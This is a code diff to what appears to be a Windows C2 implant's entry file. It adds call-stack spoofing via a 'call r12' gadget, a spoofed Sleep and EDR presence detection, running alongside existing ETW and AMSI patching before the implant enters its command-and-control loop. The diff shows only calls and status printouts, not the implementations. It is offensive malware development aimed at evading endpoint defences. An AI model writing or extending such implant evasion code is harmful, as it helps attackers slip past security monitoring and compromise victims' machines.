@@ -15,6 +15,8 @@
 #include "injection.h"
 #include "transport.h"
 #include "evasion.h"
+#include "edr.h"
+#include "callstack.h"
 #include <stdio.h>
 #include <stdlib.h>
 
@@ -122,6 +124,15 @@ static BOOL TestEvasion(VOID) {
     printf("    [%c] ETW patch: %s\n", PatchEtw() ? '+' : '-', "OK");
     printf("    [*] Patching AMSI...\n");
     printf("    [%c] AMSI patch: %s\n", PatchAmsi() ? '+' : '-', "OK");
+
+    printf("    [*] Call-stack spoofing (call r12 gadget)...\n");
+    printf("    [%c] Gadget init: %s\n", InitCallStackSpoofing() ? '+' : '-', InitCallStackSpoofing() ? "OK" : "FAILED");
+    printf("    [*] Spoofed Sleep (1ms)...\n");
+    SpoofedSleep(1);
+    printf("    [+] Spoofed Sleep returned cleanly\n");
+
+    printf("    [*] EDR presence detection...\n");
+    EdrReport();
     return TRUE;
 }
 
@@ -164,6 +175,9 @@ int main(int argc, char* argv[]) {
         printf("============================================\n\n");
         InitializeNtSyscalls();
         ImplantHeapInit();
+        RunAllEvasion();
+        InitCallStackSpoofing();
+        DetectEdr();
         IMPLANT_CONFIG config; BuildConfig(&config);
         ImplantMain(&config);
         return 0;
@@ -202,8 +216,10 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
 
     // Step 3: Run evasion before anything else
     RunAllEvasion();
+    InitCallStackSpoofing();
+    DetectEdr();
 
-    // Step 3: Enter C2 loop
+    // Step 4: Enter C2 loop
     IMPLANT_CONFIG config;
     BuildConfig(&config);
     ImplantMain(&config);
